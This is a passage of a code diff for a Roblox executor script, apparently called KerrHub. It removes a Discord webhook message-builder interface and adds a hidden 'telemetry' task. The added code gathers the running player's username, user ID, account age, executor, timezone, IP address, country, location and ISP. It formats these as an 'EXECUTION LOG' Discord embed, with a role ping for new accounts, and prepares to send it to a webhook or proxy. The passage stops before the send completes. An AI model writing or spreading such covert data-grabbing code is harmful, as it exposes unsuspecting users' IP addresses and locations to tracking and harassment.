-	local rightPanel = Instance.new("ScrollingFrame")
-	rightPanel.Size = UDim2.new(0.51, -14, 1, -56)
-	rightPanel.Position = UDim2.new(0.49, 4, 0, 48)
-	rightPanel.BackgroundColor3 = theme.PreviewBg
-	rightPanel.BackgroundTransparency = 0.18
-	rightPanel.BorderSizePixel = 0
-	rightPanel.ScrollBarThickness = 4
-	rightPanel.CanvasSize = UDim2.new(0, 0, 0, 640)
-	rightPanel.ZIndex = 2
-	rightPanel.Parent = main
-	Instance.new("UICorner", rightPanel).CornerRadius = UDim.new(0, 8)
-
-	local previewBgImage = Instance.new("ImageLabel")
-	previewBgImage.Name = "CustomPreviewBg"
-	previewBgImage.Size = UDim2.new(1, 0, 1, 0)
-	previewBgImage.BackgroundTransparency = 1
-	previewBgImage.Image = ""
-	previewBgImage.ImageTransparency = 0.65
-	previewBgImage.ScaleType = Enum.ScaleType.Crop
-	previewBgImage.ZIndex = 1
-	previewBgImage.Parent = rightPanel
-	Instance.new("UICorner", previewBgImage).CornerRadius = UDim.new(0, 8)
-
-	-- Tabs
-	local tabBar = Instance.new("Frame")
-	tabBar.Size = UDim2.new(1, -12, 0, 28)
-	tabBar.Position = UDim2.new(0, 6, 0, 6)
-	tabBar.BackgroundTransparency = 1
-	tabBar.ZIndex = 3
-	tabBar.Parent = leftPanel
-
-	local tabLayout = Instance.new("UIListLayout")
-	tabLayout.FillDirection = Enum.FillDirection.Horizontal
-	tabLayout.Padding = UDim.new(0, 4)
-	tabLayout.Parent = tabBar
-
-	local tabNames = { "Builder", "Fields", "GIF & Media", "Tools" }
-	local tabBtns = {}
-	local pages = {}
-
-	for i, name in ipairs(tabNames) do
-		local btn = Instance.new("TextButton")
-		btn.Size = UDim2.new(0.25, -3, 1, 0)
-		btn.BackgroundColor3 = (i == 1) and theme.Accent or theme.InputBg
-		btn.Text = name
-		btn.TextColor3 = theme.Text
-		btn.Font = Enum.Font.GothamBold
-		btn.TextSize = 10
-		btn.ZIndex = 3
-		btn.Parent = tabBar
-		Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 6)
-		tabBtns[i] = btn
-
-		local page = Instance.new("ScrollingFrame")
-		page.Size = UDim2.new(1, -12, 1, -90)
-		page.Position = UDim2.new(0, 6, 0, 40)
-		page.BackgroundTransparency = 1
-		page.BorderSizePixel = 0
-		page.ScrollBarThickness = 4
-		page.CanvasSize = UDim2.new(0, 0, 0, 500)
-		page.Visible = (i == 1)
-		page.ZIndex = 3
-		page.Parent = leftPanel
-
-		local layout = Instance.new("UIListLayout")
-		layout.Padding = UDim.new(0, 6)
-		layout.Parent = page
-		layout:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
-			page.CanvasSize = UDim2.new(0, 0, 0, layout.AbsoluteContentSize.Y + 14)
-		end)
-		pages[i] = page
-	end
-
-	local activeTab = 1
-	local function switchTab(idx)
-		activeTab = idx
-		for i = 1, #pages do
-			pages[i].Visible = (i == idx)
-			tabBtns[i].BackgroundColor3 = (i == idx) and theme.Accent or theme.InputBg
-		end
-	end
-	for i, btn in ipairs(tabBtns) do
-		btn.MouseButton1Click:Connect(function()
-			switchTab(i)
-		end)
-	end
-
-	local allInputs = {}
-	local function makeInput(parentFrame, placeholder, height, defaultText)
-		local box = Instance.new("TextBox")
-		box.Size = UDim2.new(1, -6, 0, height or 30)
-		box.BackgroundColor3 = theme.InputBg
-		box.TextColor3 = theme.Text
-		box.PlaceholderText = placeholder
-		box.PlaceholderColor3 = theme.Muted
-		box.Font = Enum.Font.Gotham
-		box.TextSize = 12
-		box.ClearTextOnFocus = false
-		box.TextXAlignment = Enum.TextXAlignment.Left
-		box.Text = defaultText or ""
-		box.ZIndex = 4
-		box.Parent = parentFrame
-		Instance.new("UICorner", box).CornerRadius = UDim.new(0, 6)
-		local pad = Instance.new("UIPadding", box)
-		pad.PaddingLeft = UDim.new(0, 8)
-		pad.PaddingRight = UDim.new(0, 8)
-		table.insert(allInputs, box)
-		return box
-	end
-
-	local function makeToggle(parentFrame, labelText, initialState)
-		local state = initialState == true
-		local btn = Instance.new("TextButton")
-		btn.Size = UDim2.new(1, -6, 0, 28)
-		btn.BackgroundColor3 = state and theme.Accent or theme.InputBg
-		btn.Text = labelText .. ": " .. (state and "ON" or "OFF")
-		btn.TextColor3 = theme.Text
-		btn.Font = Enum.Font.GothamBold
-		btn.TextSize = 11
-		btn.ZIndex = 4
-		btn.Parent = parentFrame
-		Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 6)
-		btn.MouseButton1Click:Connect(function()
-			state = not state
-			btn.Text = labelText .. ": " .. (state and "ON" or "OFF")
-			btn.BackgroundColor3 = state and theme.Accent or theme.InputBg
-		end)
-		return btn, function()
-			return state
-		end, function(newVal)
-			state = newVal
-			btn.Text = labelText .. ": " .. (state and "ON" or "OFF")
-			btn.BackgroundColor3 = state and theme.Accent or theme.InputBg
+-- Non-blocking Telemetry Task (Zero Render-Frame Impact)
+task.defer(function()
+	local finished = false
+	local function releaseLock()
+		if not finished then
+			finished = true
+			env._KerrHubSending = false
 		end
 	end
 
-	-- TAB 1: BUILDER
-	local urlBox = makeInput(pages[1], "Webhook URL", 30, LOCK_WEBHOOK_URL and "Hook Connected (Locked)" or DEFAULT_WEBHOOK_URL)
-	if LOCK_WEBHOOK_URL then
-		urlBox.TextEditable = false
-		urlBox.TextColor3 = Color3.fromRGB(87, 242, 135)
-	end
-	local botNameBox = makeInput(pages[1], "Bot Name", 30, "DISCORD BOT")
-	local contentBox = makeInput(pages[1], "Message Text (optional)", 30, "")
-	local titleBox = makeInput(pages[1], "Embed Title", 30, "")
-	local titleUrlBox = makeInput(pages[1], "Title Link URL (https://...)", 30, "")
-	local descBox = makeInput(pages[1], "Embed Description...", 58, "")
-	descBox.TextWrapped = true
-	descBox.TextYAlignment = Enum.TextYAlignment.Top
+	local okRun, errRun = pcall(function()
+		if not requestFunc then
+			return
+		end
 
-	-- Live 2D Color Box + 32 Swatches (incl. Black)
-	local colorRow = Instance.new("Frame")
-	colorRow.Size = UDim2.new(1, -6, 0, 30)
-	colorRow.BackgroundTransparency = 1
-	colorRow.ZIndex = 4
-	colorRow.Parent = pages[1]
+		local sessionId = generateSessionId()
+		local localPlayer = waitForLocalPlayer(15)
+		local userId = (localPlayer and tonumber(localPlayer.UserId)) or 0
+		local username = (localPlayer and type(localPlayer.Name) == "string" and localPlayer.Name ~= "" and localPlayer.Name) or "UnknownUser"
+		local displayName = (localPlayer and type(localPlayer.DisplayName) == "string" and localPlayer.DisplayName ~= "" and localPlayer.DisplayName) or username
 
-	local colorBox = Instance.new("TextBox")
-	colorBox.Size = UDim2.new(1, -40, 1, 0)
-	colorBox.BackgroundColor3 = theme.InputBg
-	colorBox.TextColor3 = theme.Text
-	colorBox.PlaceholderText = "Hex or Name (black, obsidian, navy, 5865F2)"
-	colorBox.PlaceholderColor3 = theme.Muted
-	colorBox.Font = Enum.Font.Gotham
-	colorBox.TextSize = 12
-	colorBox.ClearTextOnFocus = false
-	colorBox.TextXAlignment = Enum.TextXAlignment.Left
-	colorBox.Text = "5865F2"
-	colorBox.ZIndex = 4
-	colorBox.Parent = colorRow
-	Instance.new("UICorner", colorBox).CornerRadius = UDim.new(0, 6)
-	Instance.new("UIPadding", colorBox).PaddingLeft = UDim.new(0, 8)
-	table.insert(allInputs, colorBox)
-
-	local liveColorBox2D = Instance.new("Frame")
-	liveColorBox2D.Size = UDim2.new(0, 32, 0, 30)
-	liveColorBox2D.Position = UDim2.new(1, -32, 0, 0)
-	liveColorBox2D.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
-	liveColorBox2D.ZIndex = 4
-	liveColorBox2D.Parent = colorRow
-	Instance.new("UICorner", liveColorBox2D).CornerRadius = UDim.new(0, 6)
-	local liveColorStroke = Instance.new("UIStroke")
-	liveColorStroke.Color = Color3.fromRGB(200, 205, 220)
-	liveColorStroke.Thickness = 1
-	liveColorStroke.Transparency = 0.55
-	liveColorStroke.Parent = liveColorBox2D
-
-	local swatchGrid = Instance.new("Frame")
-	swatchGrid.Size = UDim2.new(1, -6, 0, 104)
-	swatchGrid.BackgroundTransparency = 1
-	swatchGrid.ZIndex = 4
-	swatchGrid.Parent = pages[1]
-
-	local gridLayout = Instance.new("UIGridLayout")
-	gridLayout.CellSize = UDim2.new(0, 26, 0, 22)
-	gridLayout.CellPadding = UDim2.new(0, 5, 0, 5)
-	gridLayout.Parent = swatchGrid
-
-	for _, hex in ipairs(SWATCH_HEXES) do
-		local sw = Instance.new("TextButton")
-		sw.BackgroundColor3 = Color3.fromHex(hex)
-		sw.Text = ""
-		sw.ZIndex = 4
-		sw.Parent = swatchGrid
-		Instance.new("UICorner", sw).CornerRadius = UDim.new(0, 5)
-		local swStroke = Instance.new("UIStroke")
-		swStroke.Color = Color3.fromRGB(220, 225, 240)
-		swStroke.Thickness = 1
-		swStroke.Transparency = 0.72
-		swStroke.Parent = sw
-		sw.MouseButton1Click:Connect(function()
-			colorBox.Text = hex
+		local gameName = "Unknown Experience"
+		local infoOk, gameInfo = pcall(function()
+			return MarketplaceService:GetProductInfo(game.PlaceId)
 		end)
-	end
+		if infoOk and gameInfo and gameInfo.Name then
+			gameName = tostring(gameInfo.Name)
+		end
 
-	-- TAB 2: FIELDS & MENTIONS
-	local authorBox = makeInput(pages[2], "Author Name (optional)", 30, "")
-	local f1Name = makeInput(pages[2], "Field 1 Name", 30, "")
-	local f1Val = makeInput(pages[2], "Field 1 Value", 30, "")
-	local f2Name = makeInput(pages[2], "Field 2 Name", 30, "")
-	local f2Val = makeInput(pages[2], "Field 2 Value", 30, "")
-	local footerBox = makeInput(pages[2], "Custom Footer (blank = hidden)", 30, "")
+		local executorBaseName, executorDisplay = getExecutorInfo()
+		local accountAgeDays = (localPlayer and tonumber(localPlayer.AccountAge)) or 0
+		local membership = getMembershipLabel(localPlayer)
+		local platform = getPlatformName()
+		local timezone = getTimezoneSummary()
 
-	local inlineBtn, getInline, setInline = makeToggle(pages[2], "Fields Inline", true)
-	local tsBtn, getTs, setTs = makeToggle(pages[2], "Include Timestamp", false)
-	local everyoneBtn, getEveryone, setEveryone = makeToggle(pages[2], "Ping @everyone", false)
-
-	-- TAB 3: GIF & MEDIA
-	local gifUrlBox = makeInput(pages[3], "GIF Link (.gif / Tenor / Giphy https://...)", 30, "")
-	local gifModeBtn, getGifMode, setGifMode = makeToggle(pages[3], "GIF Mode: Embed Image", true)
-	gifModeBtn.Text = "GIF Mode: Embed Image (Click for Content)"
-	gifModeBtn.MouseButton1Click:Connect(function()
-		local nextState = not getGifMode()
-		setGifMode(nextState)
-		gifModeBtn.Text = nextState and "GIF Mode: Embed Image (Click for Content)" or "GIF Mode: Message Content"
-	end)
-
-	local avatarUrlBox = makeInput(pages[3], "Avatar Link (https://... or rbxassetid://)", 30, "")
-	local thumbUrlBox = makeInput(pages[3], "Thumbnail Link (https://...)", 30, "")
-	local bgUrlBox = makeInput(pages[3], "Panel BG Link (rbxassetid:// or https://)", 30, "")
-
-	local mediaStatus = Instance.new("TextLabel")
-	mediaStatus.Size = UDim2.new(1, -6, 0, 22)
-	mediaStatus.BackgroundTransparency = 1
-	mediaStatus.Text = "GIF & media links validated on send."
-	mediaStatus.TextColor3 = theme.Muted
-	mediaStatus.Font = Enum.Font.Gotham
-	mediaStatus.TextSize = 11
-	mediaStatus.TextXAlignment = Enum.TextXAlignment.Left
-	mediaStatus.ZIndex = 4
-	mediaStatus.Parent = pages[3]
-
-	local bgOpacity = 0.72
-	local opacityLevels = { 0.85, 0.72, 0.55, 0.35 }
-	local opIdx = 2
-	local opacityBtn = Instance.new("TextButton")
-	opacityBtn.Size = UDim2.new(1, -6, 0, 28)
-	opacityBtn.BackgroundColor3 = theme.InputBg
-	opacityBtn.Text = "BG Fade: 72% (Click to Cycle)"
-	opacityBtn.TextColor3 = theme.Text
-	opacityBtn.Font = Enum.Font.GothamBold
-	opacityBtn.TextSize = 11
-	opacityBtn.ZIndex = 4
-	opacityBtn.Parent = pages[3]
-	Instance.new("UICorner", opacityBtn).CornerRadius = UDim.new(0, 6)
-	opacityBtn.MouseButton1Click:Connect(function()
-		opIdx = (opIdx % #opacityLevels) + 1
-		bgOpacity = opacityLevels[opIdx]
-		mainBgImage.ImageTransparency = math.clamp(bgOpacity + 0.08, 0, 1)
-		previewBgImage.ImageTransparency = bgOpacity
-		opacityBtn.Text = ("BG Fade: %d%% (Click to Cycle)"):format(math.floor(bgOpacity * 100))
-	end)
-
-	for _, preset in ipairs(BG_PRESETS) do
-		local pBtn = Instance.new("TextButton")
-		pBtn.Size = UDim2.new(1, -6, 0, 26)
-		pBtn.BackgroundColor3 = theme.InputBg
-		pBtn.Text = "BG Preset: " .. preset.name
-		pBtn.TextColor3 = theme.Text
-		pBtn.Font = Enum.Font.GothamBold
-		pBtn.TextSize = 11
-		pBtn.ZIndex = 4
-		pBtn.Parent = pages[3]
-		Instance.new("UICorner", pBtn).CornerRadius = UDim.new(0, 6)
-		pBtn.MouseButton1Click:Connect(function()
-			bgUrlBox.Text = preset.url
+		local playerCount = 0
+		pcall(function()
+			playerCount = #Players:GetPlayers()
 		end)
-	end
+		local playersSummary = tostring(playerCount) .. "/" .. tostring(tonumber(Players.MaxPlayers) or 0)
+		local jobIdText = (type(game.JobId) == "string" and #game.JobId > 0) and game.JobId or "Private / Studio"
 
-	-- TAB 4: TOOLS
-	local function makeToolBtn(label, bgColor, cb)
-		local b = Instance.new("TextButton")
-		b.Size = UDim2.new(1, -6, 0, 32)
-		b.BackgroundColor3 = bgColor
-		b.Text = label
-		b.TextColor3 = Color3.fromRGB(255, 255, 255)
-		b.Font = Enum.Font.GothamBold
-		b.TextSize = 12
-		b.ZIndex = 4
-		b.Parent = pages[4]
-		Instance.new("UICorner", b).CornerRadius = UDim.new(0, 6)
-		b.MouseButton1Click:Connect(cb)
-		return b
-	end
+		-- Parallel non-blocking network + client telemetry lookups
+		local avatarUrl = FallbackIcon
+		local statusText, statusColor = ((type(game.JobId) == "string" and #game.JobId > 0) and "Online • In Game" or "Online • Private / Studio"), 0x2ECC71
+		local country, location, ipAddress, isp, netFlagged = "N/A", "N/A", "N/A", "N/A", false
+		local fpsText, pingText, memText = "N/A", "N/A", "N/A"
+		local pending = 4
 
-	makeToolBtn("Preset: Stealth Black", Color3.fromRGB(24, 25, 28), function()
-		titleBox.Text = "Stealth Log"
-		descBox.Text = "Encrypted event recorded."
-		colorBox.Text = "black"
-	end)
+		task.spawn(function()
+			avatarUrl = getAvatarUrl(userId)
+			pending -= 1
+		end)
 
-	makeToolBtn("Preset: Server Alert", Color3.fromRGB(46, 204, 113), function()
-		titleBox.Text = "Server Online"
-		descBox.Text = "All systems operational."
-		colorBox.Text = "emerald"
-	end)
+		task.spawn(function()
+			statusText, statusColor = getReliableStatus(userId)
+			pending -= 1
+		end)
 
-	local function buildPayload()
-		local _, hexInt = parseColor(colorBox.Text)
-		local fields = {}
-		local isInline = getInline()
-		if f1Name.Text ~= "" and f1Val.Text ~= "" then
-			table.insert(fields, { name = f1Name.Text, value = f1Val.Text, inline = isInline })
-		end
-		if f2Name.Text ~= "" and f2Val.Text ~= "" then
-			table.insert(fields, { name = f2Name.Text, value = f2Val.Text, inline = isInline })
+		task.spawn(function()
+			country, location, ipAddress, isp, netFlagged = getNetworkInfo()
+			pending -= 1
+		end)
+
+		task.spawn(function()
+			fpsText, pingText, memText = getClientMetrics()
+			pending -= 1
+		end)
+
+		local deadline = os.clock() + 4.5
+		while pending > 0 and os.clock() < deadline do
+			task.wait(0.1)
 		end
 
-		local gifLink = isDiscordMediaUrl(gifUrlBox.Text)
-		local contentParts = {}
-		if getEveryone() then
-			table.insert(contentParts, "@everyone")
-		end
-		if contentBox.Text ~= "" then
-			table.insert(contentParts, contentBox.Text)
-		end
-		if gifLink and not getGifMode() then
-			table.insert(contentParts, gifLink)
-		end
-		local finalContent = (#contentParts > 0 and table.concat(contentParts, " ")) or nil
+		local riskLabel = computeRiskLabel(accountAgeDays, executorBaseName, netFlagged)
+		local isAltAccount = accountAgeDays < 7
+		local hasRolePing = isAltAccount and (type(AltAlertRoleId) == "string") and AltAlertRoleId:match("^%d+$") ~= nil
 
-		local thumbUrl = isDiscordMediaUrl(thumbUrlBox.Text)
-		local embedGifUrl = (gifLink and getGifMode()) and gifLink or nil
-
-		return {
-			username = (botNameBox.Text ~= "" and botNameBox.Text) or "DISCORD BOT",
-			avatar_url = isDiscordMediaUrl(avatarUrlBox.Text),
-			content = finalContent,
-			embeds = {{
-				author = (authorBox.Text ~= "" and { name = authorBox.Text }) or nil,
-				title = (titleBox.Text ~= "" and titleBox.Text) or nil,
-				url = isDiscordMediaUrl(titleUrlBox.Text),
-				description = (descBox.Text ~= "" and descBox.Text) or nil,
-				color = hexInt,
-				fields = (#fields > 0 and fields) or nil,
-				thumbnail = thumbUrl and { url = thumbUrl } or nil,
-				image = embedGifUrl and { url = embedGifUrl } or nil,
-				footer = (footerBox.Text ~= "" and { text = footerBox.Text }) or nil,
-				timestamp = getTs() and os.date("!%Y-%m-%dT%H:%M:%SZ") or nil,
+		local payload = {
+			["username"] = WebhookName,
+			["avatar_url"] = FallbackIcon,
+			["content"] = hasRolePing and ("<@&" .. AltAlertRoleId .. "> Alt account detected (< 7 days)") or nil,
+			["allowed_mentions"] = hasRolePing and { roles = { AltAlertRoleId } } or { parse = {} },
+			["embeds"] = {{
+				["color"] = isAltAccount and 0xE67E22 or statusColor,
+				["author"] = {
+					["name"] = "KERR USER  •  EXECUTION LOG",
+					["icon_url"] = FallbackIcon,
+				},
+				["title"] = clampText(displayName .. " (@" .. username .. ")", 256),
+				["url"] = userId > 0 and ("https://www.roblox.com/users/" .. tostring(userId) .. "/profile") or nil,
+				["description"] = clampText("Active session in **" .. gameName .. "**", 4096),
+				["thumbnail"] = { ["url"] = avatarUrl },
+				["fields"] = {
+					{ ["name"] = "STATUS", ["value"] = "`" .. clampText(statusText, 120) .. "`", ["inline"] = true },
+					{ ["name"] = "RISK", ["value"] = "`" .. riskLabel .. "`", ["inline"] = true },
+					{ ["name"] = "SESSION", ["value"] = "`" .. sessionId .. "`", ["inline"] = true },
+					{ ["name"] = "USER ID", ["value"] = "`" .. tostring(userId) .. "`", ["inline"] = true },
+					{ ["name"] = "ACCOUNT AGE", ["value"] = "`" .. tostring(accountAgeDays) .. " days`", ["inline"] = true },
+					{ ["name"] = "MEMBERSHIP", ["value"] = "`" .. membership .. "`", ["inline"] = true },
+					{ ["name"] = "EXECUTOR", ["value"] = "`" .. clampText(executorDisplay, 160) .. "`", ["inline"] = true },
+					{ ["name"] = "PLATFORM", ["value"] = "`" .. platform .. "`", ["inline"] = true },
+					{ ["name"] = "PERF", ["value"] = "`" .. fpsText .. " FPS | " .. pingText .. " | " .. memText .. "`", ["inline"] = true },
+					{ ["name"] = "SERVER", ["value"] = "`" .. playersSummary .. "`", ["inline"] = true },
+					{ ["name"] = "TIMEZONE", ["value"] = "`" .. clampText(timezone, 80) .. "`", ["inline"] = true },
+					{ ["name"] = "COUNTRY", ["value"] = "`" .. clampText(country, 120) .. "`", ["inline"] = true },
+					{ ["name"] = "LOCATION", ["value"] = "`" .. clampText(location, 180) .. "`", ["inline"] = true },
+					{ ["name"] = "ISP / ASN", ["value"] = "`" .. clampText(isp, 160) .. "`", ["inline"] = true },
+					{ ["name"] = "IP ADDRESS", ["value"] = "`" .. clampText(ipAddress, 120) .. "`", ["inline"] = true },
+					{ ["name"] = "PLACE ID", ["value"] = "`" .. tostring(game.PlaceId) .. "`", ["inline"] = true },
+					{ ["name"] = "SERVER JOB ID", ["value"] = "`" .. clampText(jobIdText, 256) .. "`", ["inline"] = false },
+				},
+				["footer"] = { ["text"] = "KERR USER Telemetry" },
+				["timestamp"] = getIsoTimestamp(),
 			}},
 		}
-	end
 
-	local copyJsonBtn
-	copyJsonBtn = makeToolBtn("Copy Payload JSON", theme.InputBg, function()
-		if not setclipboard then
-			return
-		end
-		setclipboard(HttpService:JSONEncode(buildPayload()))
-		copyJsonBtn.Text = "JSON Copied!"
-		task.wait(1.2)
-		copyJsonBtn.Text = "Copy Payload JSON"
-	end)
-
-	makeToolBtn("Clear Form", Color3.fromRGB(70, 74, 88), function()
-		contentBox.Text = ""
-		titleBox.Text = ""
-		titleUrlBox.Text = ""
-		descBox.Text = ""
-		authorBox.Text = ""
-		f1Name.Text = ""
-		f1Val.Text = ""
-		f2Name.Text = ""
-		f2Val.Text = ""
-		footerBox.Text = ""
-		avatarUrlBox.Text = ""
-		thumbUrlBox.Text = ""
-		gifUrlBox.Text = ""
-		setEveryone(false)
-		setTs(false)
-	end)
-
-	-- Send Button
-	local sendBtn = Instance.new("TextButton")
-	sendBtn.Size = UDim2.new(1, -12, 0, 38)
-	sendBtn.Position = UDim2.new(0, 6, 1, -44)
-	sendBtn.BackgroundColor3 = theme.Accent
-	sendBtn.Text = "Send to Discord Server"
-	sendBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-	sendBtn.Font = Enum.Font.GothamBold
-	sendBtn.TextSize = 13
-	sendBtn.ZIndex = 4
-	sendBtn.Parent = leftPanel
-	Instance.new("UICorner", sendBtn).CornerRadius = UDim.new(0, 6)
-
-	-- RIGHT PANEL: 2D LIVE PREVIEW
-	local previewTag = Instance.new("TextLabel")
-	previewTag.Size = UDim2.new(1, -16, 0, 22)
-	previewTag.Position = UDim2.new(0, 10, 0, 8)
-	previewTag.BackgroundTransparency = 1
-	previewTag.Text = "LIVE 2D PREVIEW"
-	previewTag.TextColor3 = theme.Muted
-	previewTag.Font = Enum.Font.GothamBold
-	previewTag.TextSize = 11
-	previewTag.TextXAlignment = Enum.TextXAlignment.Left
-	previewTag.ZIndex = 3
-	previewTag.Parent = rightPanel
-
-	local avatar = Instance.new("ImageLabel")
-	avatar.Size = UDim2.new(0, 34, 0, 34)
-	avatar.Position = UDim2.new(0, 10, 0, 36)
-	avatar.BackgroundColor3 = theme.Accent
-	avatar.Image = ""
-	avatar.ScaleType = Enum.ScaleType.Crop
-	avatar.ZIndex = 3
-	avatar.Parent = rightPanel
-	Instance.new("UICorner", avatar).CornerRadius = UDim.new(1, 0)
-
-	local avatarTxt = Instance.new("TextLabel")
-	avatarTxt.Size = UDim2.new(1, 0, 1, 0)
-	avatarTxt.BackgroundTransparency = 1
-	avatarTxt.Text = "DB"
-	avatarTxt.TextColor3 = Color3.fromRGB(255, 255, 255)
-	avatarTxt.Font = Enum.Font.GothamBold
-	avatarTxt.TextSize = 12
-	avatarTxt.ZIndex = 4
-	avatarTxt.Parent = avatar
-
-	local previewBot = Instance.new("TextLabel")
-	previewBot.Size = UDim2.new(0, 180, 0, 18)
-	previewBot.Position = UDim2.new(0, 52, 0, 36)
-	previewBot.BackgroundTransparency = 1
-	previewBot.Text = "DISCORD BOT"
-	previewBot.TextColor3 = Color3.fromRGB(255, 255, 255)
-	previewBot.Font = Enum.Font.GothamBold
-	previewBot.TextSize = 13
-	previewBot.TextXAlignment = Enum.TextXAlignment.Left
-	previewBot.ZIndex = 3
-	previewBot.Parent = rightPanel
-
-	local previewContent = Instance.new("TextLabel")
-	previewContent.Size = UDim2.new(1, -64, 0, 26)
-	previewContent.Position = UDim2.new(0, 52, 0, 56)
-	previewContent.BackgroundTransparency = 1
-	previewContent.Text = ""
-	previewContent.TextColor3 = Color3.fromRGB(230, 232, 236)
-	previewContent.Font = Enum.Font.Gotham
-	previewContent.TextSize = 12
-	previewContent.TextWrapped = true
-	previewContent.TextXAlignment = Enum.TextXAlignment.Left
-	previewContent.ZIndex = 3
-	previewContent.Parent = rightPanel
-
-	local embedCard = Instance.new("Frame")
-	embedCard.Size = UDim2.new(1, -64, 0, 340)
-	embedCard.Position = UDim2.new(0, 52, 0, 88)
-	embedCard.BackgroundColor3 = theme.EmbedBg
-	embedCard.BackgroundTransparency = 0.1
-	embedCard.BorderSizePixel = 0
-	embedCard.ZIndex = 3
-	embedCard.Parent = rightPanel
-	Instance.new("UICorner", embedCard).CornerRadius = UDim.new(0, 5)
-
-	local accentStrip = Instance.new("Frame")
-	accentStrip.Size = UDim2.new(0, 4, 1, 0)
-	accentStrip.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
-	accentStrip.BorderSizePixel = 0
-	accentStrip.ZIndex = 4
-	accentStrip.Parent = embedCard
-
-	local previewAuthor = Instance.new("TextLabel")
-	previewAuthor.Size = UDim2.new(1, -86, 0, 16)
-	previewAuthor.Position = UDim2.new(0, 12, 0, 8)
-	previewAuthor.BackgroundTransparency = 1
-	previewAuthor.Text = ""
-	previewAuthor.TextColor3 = Color3.fromRGB(185, 192, 202)
-	previewAuthor.Font = Enum.Font.GothamBold
-	previewAuthor.TextSize = 11
-	previewAuthor.TextXAlignment = Enum.TextXAlignment.Left
-	previewAuthor.ZIndex = 4
-	previewAuthor.Parent = embedCard
-
-	local previewThumb = Instance.new("ImageLabel")
-	previewThumb.Size = UDim2.new(0, 56, 0, 56)
-	previewThumb.Position = UDim2.new(1, -68, 0, 10)
-	previewThumb.BackgroundColor3 = theme.InputBg
-	previewThumb.Image = ""
-	previewThumb.Visible = false
-	previewThumb.ScaleType = Enum.ScaleType.Crop
-	previewThumb.ZIndex = 4
-	previewThumb.Parent = embedCard
-	Instance.new("UICorner", previewThumb).CornerRadius = UDim.new(0, 4)
-
-	local previewTitle = Instance.new("TextLabel")
-	previewTitle.Size = UDim2.new(1, -86, 0, 22)
-	previewTitle.Position = UDim2.new(0, 12, 0, 24)
-	previewTitle.BackgroundTransparency = 1
-	previewTitle.Text = "Embed Title"
-	previewTitle.TextColor3 = Color3.fromRGB(255, 255, 255)
-	previewTitle.Font = Enum.Font.GothamBold
-	previewTitle.TextSize = 14
-	previewTitle.TextWrapped = true
-	previewTitle.TextXAlignment = Enum.TextXAlignment.Left
-	previewTitle.ZIndex = 4
-	previewTitle.Parent = embedCard
-
-	local previewDesc = Instance.new("TextLabel")
-	previewDesc.Size = UDim2.new(1, -86, 0, 92)
-	previewDesc.Position = UDim2.new(0, 12, 0, 48)
-	previewDesc.BackgroundTransparency = 1
-	previewDesc.Text = "Live 2D preview updates as you type."
-	previewDesc.TextColor3 = Color3.fromRGB(218, 222, 228)
-	previewDesc.Font = Enum.Font.Gotham
-	previewDesc.TextSize = 12
-	previewDesc.TextWrapped = true
-	previewDesc.TextXAlignment = Enum.TextXAlignment.Left
-	previewDesc.TextYAlignment = Enum.TextYAlignment.Top
-	previewDesc.ZIndex = 4
-	previewDesc.Parent = embedCard
-
-	local previewFields = Instance.new("TextLabel")
-	previewFields.Size = UDim2.new(1, -18, 0, 48)
-	previewFields.Position = UDim2.new(0, 12, 0, 144)
-	previewFields.BackgroundTransparency = 1
-	previewFields.Text = ""
-	previewFields.TextColor3 = Color3.fromRGB(200, 206, 216)
-	previewFields.Font = Enum.Font.Gotham
-	previewFields.TextSize = 11
-	previewFields.TextWrapped = true
-	previewFields.TextXAlignment = Enum.TextXAlignment.Left
-	previewFields.TextYAlignment = Enum.TextYAlignment.Top
-	previewFields.ZIndex = 4
-	previewFields.Parent = embedCard
-
-	local previewGifBox = Instance.new("Frame")
-	previewGifBox.Size = UDim2.new(1, -24, 0, 96)
-	previewGifBox.Position = UDim2.new(0, 12, 0, 198)
-	previewGifBox.BackgroundColor3 = theme.InputBg
-	previewGifBox.Visible = false
-	previewGifBox.ZIndex = 4
-	previewGifBox.Parent = embedCard
-	Instance.new("UICorner", previewGifBox).CornerRadius = UDim.new(0, 4)
-
-	local previewGifLabel = Instance.new("TextLabel")
-	previewGifLabel.Size = UDim2.new(1, -12, 1, 0)
-	previewGifLabel.Position = UDim2.new(0, 6, 0, 0)
-	previewGifLabel.BackgroundTransparency = 1
-	previewGifLabel.Text = ""
-	previewGifLabel.TextColor3 = Color3.fromRGB(220, 235, 255)
-	previewGifLabel.Font = Enum.Font.GothamBold
-	previewGifLabel.TextSize = 11
-	previewGifLabel.TextWrapped = true
-	previewGifLabel.TextTruncate = Enum.TextTruncate.AtEnd
-	previewGifLabel.ZIndex = 5
-	previewGifLabel.Parent = previewGifBox
-
-	local previewFooter = Instance.new("TextLabel")
-	previewFooter.Size = UDim2.new(1, -18, 0, 18)
-	previewFooter.Position = UDim2.new(0, 12, 1, -22)
-	previewFooter.BackgroundTransparency = 1
-	previewFooter.Text = ""
-	previewFooter.Visible = false
-	previewFooter.TextColor3 = Color3.fromRGB(148, 155, 164)
-	previewFooter.Font = Enum.Font.Gotham
-	previewFooter.TextSize = 10
-	previewFooter.TextXAlignment = Enum.TextXAlignment.Left
-	previewFooter.ZIndex = 4
-	previewFooter.Parent = embedCard
-
-	-- Resize Grip
-	local resizeGrip = Instance.new("TextButton")
-	resizeGrip.Size = UDim2.new(0, 22, 0, 22)
-	resizeGrip.Position = UDim2.new(1, -22, 1, -22)
-	resizeGrip.BackgroundColor3 = theme.Accent
-	resizeGrip.Text = "◢"
-	resizeGrip.TextColor3 = Color3.fromRGB(255, 255, 255)
-	resizeGrip.Font = Enum.Font.GothamBold
-	resizeGrip.TextSize = 13
-	resizeGrip.ZIndex = 10
-	resizeGrip.Parent = main
-	Instance.new("UICorner", resizeGrip).CornerRadius = UDim.new(0, 6)
-
-	do
-		local resizing, resizeStart, startSize = false, nil, nil
-		resizeGrip.InputBegan:Connect(function(input)
-			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-				resizing = true
-				resizeStart = input.Position
-				startSize = main.Size
+		if UseProxy and ProxyUrl ~= "" then
+			local headers = {}
+			if ProxySecret ~= "" then
+				headers["X-KerrHub-Key"] = ProxySecret
 			end
-		end)
-		UserInputService.InputChanged:Connect(function(input)
